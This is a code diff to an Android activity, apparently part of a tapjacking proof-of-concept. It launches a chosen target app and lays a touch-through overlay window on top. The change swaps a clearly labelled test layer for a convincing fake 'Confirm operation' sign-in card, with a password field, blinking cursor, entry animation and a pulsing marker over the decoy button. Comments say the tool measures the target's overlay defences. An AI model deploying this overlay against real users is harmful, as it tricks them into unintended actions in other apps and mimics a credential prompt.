@@ -1,9 +1,14 @@
 package dev.tapkit;
 
+import android.animation.ObjectAnimator;
+import android.animation.ValueAnimator;
 import android.app.Activity;
 import android.content.SharedPreferences;
+import android.graphics.Canvas;
 import android.graphics.Color;
+import android.graphics.Paint;
 import android.graphics.PixelFormat;
+import android.graphics.drawable.GradientDrawable;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
@@ -12,57 +17,66 @@ import android.util.Log;
 import android.view.Gravity;
 import android.view.View;
 import android.view.WindowManager;
+import android.view.animation.DecelerateInterpolator;
 import android.widget.Button;
 import android.widget.LinearLayout;
 import android.widget.TextView;
 
 /**
- * Sobreposicao sobre o alvo (tapjacking).
+ * Sobreposicao sobre o alvo (tapjacking), com apresentacao realista.
  *
- * Cria uma janela TYPE_APPLICATION_OVERLAY com FLAG_NOT_TOUCHABLE: os toques
- * atravessam para o aplicativo que esta por baixo. Se o alvo usar
- * setHideOverlayWindows(true) ou HIDE_OVERLAY_WINDOWS, o sistema esconde a
- * camada; se usar setFilterTouchesWhenObscured(true), o alvo descarta o toque
- * marcado como obscurado. Sem as duas defesas, o toque que o usuario ve a
- * camada de cima chega ao alvo.
+ * A camada nao e' um retangulo laranja: e' um cartao que imita a tela de
+ * confirmacao de um aplicativo (titulo, mensagem e um campo), com animacao de
+ * entrada (fade + deslize) e um indicador de toque que pulsa no ponto onde o
+ * usuario acha que esta tocando.
  *
- * A camada e' semitransparente de proposito, para que as duas superficies
- * apareçam na mesma captura.
+ * O ponto tecnico continua o mesmo: a janela e' criada com FLAG_NOT_TOUCHABLE,
+ * de modo que o toque atravessa para o aplicativo de baixo. O cartao e' a
+ * isca; o alvo e' quem executa a acao.
+ *
+ * Defesas que o teste mede no alvo:
+ *  - HIDE_OVERLAY_WINDOWS / setHideOverlayWindows(true): a camada nem aparece;
+ *  - setFilterTouchesWhenObscured(true): o alvo descarta o toque marcado como
+ *    obscurado.
  */
 public class OverlayActivity extends Activity {
 
     private static final String TAG = "POC-OVERLAY";
+    private static final int LARANJA = 0xFFEA5F2A;
+    private static final int CARTAO = 0xFF151A22;
+
     private WindowManager wm;
     private View camada;
+    private TouchRipple ripple;
 
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
+
+        SharedPreferences p = getSharedPreferences(ManagerActivity.PREFS, MODE_PRIVATE);
+        final String pkg = p.getString(ManagerActivity.K_ALVO_PKG, "");
+        final String lbl = p.getString(ManagerActivity.K_ALVO_LABEL, "");
 
         LinearLayout raiz = new LinearLayout(this);
         raiz.setOrientation(LinearLayout.VERTICAL);
         raiz.setBackgroundColor(Color.parseColor("#0B1220"));
         raiz.setPadding(48, 48, 48, 48);
 
-        SharedPreferences p = getSharedPreferences(ManagerActivity.PREFS, MODE_PRIVATE);
-        final String pkg = p.getString(ManagerActivity.K_ALVO_PKG, "");
-        final String lbl = p.getString(ManagerActivity.K_ALVO_LABEL, "");
-
         TextView t = new TextView(this);
         t.setTextColor(Color.WHITE);
         t.setTextSize(14);
-        t.setText("Sobreposicao\n\nAlvo: " + lbl + "\n" + pkg
-                + "\n\nA camada e' criada com FLAG_NOT_TOUCHABLE: o toque "
-                + "passa para o aplicativo de baixo.");
+        t.setText("Overlay\n\nTarget: " + lbl + "\n" + pkg
+                + "\n\nThe layer mimics a confirmation prompt. It is "
+                + "FLAG_NOT_TOUCHABLE: the touch falls through to the app underneath.");
         raiz.addView(t);
 
         Button b1 = new Button(this);
-        b1.setText("Lancar alvo e aplicar camada");
+        b1.setText("Launch target and apply layer");
         b1.setOnClickListener(v -> lancarAlvo(pkg));
         raiz.addView(b1);
 
         Button b2 = new Button(this);
-        b2.setText("Remover camada");
+        b2.setText("Remove layer");
         b2.setOnClickListener(v -> removerCamada());
         raiz.addView(b2);
 
@@ -72,13 +86,12 @@ public class OverlayActivity extends Activity {
     private void lancarAlvo(String pkg) {
         android.content.Intent i = getPackageManager().getLaunchIntentForPackage(pkg);
         if (i == null) {
-            Log.w(TAG, "sem activity de lancamento para " + pkg);
+            Log.w(TAG, "no launcher activity for " + pkg);
             return;
         }
-        Log.i(TAG, "lancando alvo " + pkg);
+        Log.i(TAG, "launching target " + pkg);
         startActivity(i);
-        // a camada entra depois que o alvo ja esta em primeiro plano
-        new Handler(Looper.getMainLooper()).postDelayed(this::aplicarCamada, 1500);
+        new Handler(Looper.getMainLooper()).postDelayed(this::aplicarCamada, 1400);
     }
 
     private void aplicarCamada() {
@@ -87,46 +100,159 @@ public class OverlayActivity extends Activity {
         }
         wm = (WindowManager) getSystemService(WINDOW_SERVICE);
 
-        LinearLayout c = new LinearLayout(this);
-        c.setOrientation(LinearLayout.VERTICAL);
-        c.setGravity(Gravity.TOP | Gravity.CENTER_HORIZONTAL);
-        c.setPadding(0, 60, 0, 0);
-        c.setBackgroundColor(Color.argb(110, 234, 95, 42));
+        int larguraTela = getResources().getDisplayMetrics().widthPixels;
+        int alturaTela = getResources().getDisplayMetrics().heightPixels;
 
-        TextView av = new TextView(this);
-        av.setText("CAMADA DE TESTE");
-        av.setTextColor(Color.WHITE);
-        av.setTextSize(22);
-        c.addView(av);
+        // --- o cartao que imita a confirmacao do app ---
+        LinearLayout cartao = new LinearLayout(this);
+        cartao.setOrientation(LinearLayout.VERTICAL);
+        cartao.setPadding(dp(24), dp(22), dp(24), dp(18));
 
-        // A camada cobre quase todo o alvo: o bastante para a sobreposicao ficar
-        // visivel na captura sem esconder o que esta por baixo.
-        int altura = (int) (getResources().getDisplayMetrics().heightPixels * 0.72);
+        GradientDrawable fundo = new GradientDrawable();
+        fundo.setColor(CARTAO);
+        fundo.setCornerRadius(dp(18));
+        fundo.setStroke(dp(1), 0xFF2A323F);
+        cartao.setBackground(fundo);
+        cartao.setElevation(dp(12));
 
-        // TYPE_APPLICATION_OVERLAY existe a partir da API 26. Antes dela o tipo
-        // de sobreposicao e' TYPE_PHONE (depreciado, mas funcional).
+        TextView titulo = new TextView(this);
+        titulo.setText("Confirm operation");
+        titulo.setTextColor(Color.WHITE);
+        titulo.setTextSize(19);
+        cartao.addView(titulo);
+
+        TextView corpo = new TextView(this);
+        corpo.setText("To continue, confirm your sign-in details.");
+        corpo.setTextColor(0xFFAEB7C6);
+        corpo.setTextSize(14);
+        corpo.setPadding(0, dp(10), 0, dp(16));
+        cartao.addView(corpo);
+
+        final TextView campo = new TextView(this);
+        campo.setText("Password");
+        campo.setTextColor(0xFF6E7A8C);
+        campo.setTextSize(14);
+        campo.setPadding(dp(14), dp(14), dp(14), dp(14));
+        GradientDrawable caixa = new GradientDrawable();
+        caixa.setColor(0xFF0E131B);
+        caixa.setCornerRadius(dp(10));
+        caixa.setStroke(dp(1), 0xFF39445A);
+        campo.setBackground(caixa);
+        cartao.addView(campo);
+
+        // cursor piscando: o campo parece receber foco, como num app real
+        final String[] cursor = {""};
+        new Handler(Looper.getMainLooper()).post(new Runnable() {
+            boolean visivel = true;
+            @Override public void run() {
+                visivel = !visivel;
+                campo.setText("Password" + (visivel ? "|" : " "));
+                new Handler(Looper.getMainLooper()).postDelayed(this, 520);
+            }
+        });
+
+        TextView acao = new TextView(this);
+        acao.setText("Confirm");
+        acao.setTextColor(Color.WHITE);
+        acao.setTextSize(15);
+        acao.setGravity(Gravity.CENTER);
+        acao.setPadding(0, dp(14), 0, dp(14));
+        GradientDrawable botao = new GradientDrawable();
+        botao.setColor(LARANJA);
+        botao.setCornerRadius(dp(10));
+        acao.setBackground(botao);
+        LinearLayout.LayoutParams lpAcao = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        lpAcao.topMargin = dp(16);
+        cartao.addView(acao, lpAcao);
+
+        // --- janela da camada ---
+        LinearLayout invólucro = new LinearLayout(this);
+        invólucro.setOrientation(LinearLayout.VERTICAL);
+        invólucro.setGravity(Gravity.CENTER_HORIZONTAL);
+        invólucro.setPadding(dp(20), 0, dp(20), 0);
+        invólucro.addView(cartao);
+
         int tipoJanela = Build.VERSION.SDK_INT >= Build.VERSION_CODES.O
                 ? WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
                 : WindowManager.LayoutParams.TYPE_PHONE;
 
         WindowManager.LayoutParams lp = new WindowManager.LayoutParams(
-                WindowManager.LayoutParams.MATCH_PARENT,
-                altura,
+                larguraTela,
+                WindowManager.LayoutParams.WRAP_CONTENT,
                 tipoJanela,
                 WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE
                         | WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE
                         | WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN,
                 PixelFormat.TRANSLUCENT);
         lp.gravity = Gravity.TOP;
-        lp.y = 180;
+        lp.y = (int) (alturaTela * 0.30);
 
-        camada = c;
+        camada = invólucro;
+
+        // --- animacao de entrada: o cartao sobe e aparece ---
+        invólucro.setAlpha(0f);
+        invólucro.setTranslationY(dp(40));
+
         try {
             wm.addView(camada, lp);
+
+            ObjectAnimator fade = ObjectAnimator.ofFloat(invólucro, View.ALPHA, 0f, 1f);
+            fade.setDuration(280);
+            ObjectAnimator sobe = ObjectAnimator.ofFloat(invólucro, View.TRANSLATION_Y, dp(40), 0f);
+            sobe.setDuration(340);
+            sobe.setInterpolator(new DecelerateInterpolator(1.6f));
+            fade.start();
+            sobe.start();
+
+            // marcador de toque pulsando sobre o botao falso
+            ripple = new TouchRipple();
+            WindowManager.LayoutParams lpr = new WindowManager.LayoutParams(
+                    dp(140), dp(140), tipoJanela,
+                    WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE
+                            | WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE
+                            | WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN,
+                    PixelFormat.TRANSLUCENT);
+            lpr.gravity = Gravity.TOP | Gravity.CENTER_HORIZONTAL;
+            lpr.y = lp.y + dp(250);
+            wm.addView(ripple, lpr);
+            ripple.iniciar();
+
             Log.i(TAG, "camada aplicada sobre " + prefsAlvo());
         } catch (Exception e) {
             Log.e(TAG, "addView falhou: " + e);
             camada = null;
+        }
+    }
+
+    /** Circulo que pulsa, marcando o ponto onde o usuario toca na isca. */
+    private class TouchRipple extends View {
+        private final Paint p = new Paint(Paint.ANTI_ALIAS_FLAG);
+        private float escala = 0.5f;
+
+        TouchRipple() {
+            super(OverlayActivity.this);
+            p.setStyle(Paint.Style.STROKE);
+            p.setStrokeWidth(dp(3));
+            p.setColor(0xCCEA5F2A);
+        }
+
+        void iniciar() {
+            ValueAnimator a = ValueAnimator.ofFloat(0.5f, 1.0f, 0.5f);
+            a.setDuration(1200);
+            a.setRepeatCount(ValueAnimator.INFINITE);
+            a.addUpdateListener(v -> {
+                escala = (float) v.getAnimatedValue();
+                invalidate();
+            });
+            a.start();
+        }
+
+        @Override
+        protected void onDraw(Canvas c) {
+            float r = Math.min(getWidth(), getHeight()) / 2f * escala;
+            c.drawCircle(getWidth() / 2f, getHeight() / 2f, r, p);
         }
     }
 
@@ -139,6 +265,10 @@ public class OverlayActivity extends Activity {
         if (camada != null && wm != null) {
             try {
                 wm.removeView(camada);
+                if (ripple != null) {
+                    wm.removeView(ripple);
+                    ripple = null;
+                }
                 Log.i(TAG, "camada removida");
             } catch (Exception ignored) {
             }
@@ -150,5 +280,9 @@ public class OverlayActivity extends Activity {
     protected void onDestroy() {
         removerCamada();
         super.onDestroy();
+    }
+
+    private int dp(int v) {
+        return Math.round(v * getResources().getDisplayMetrics().density);
     }
 }
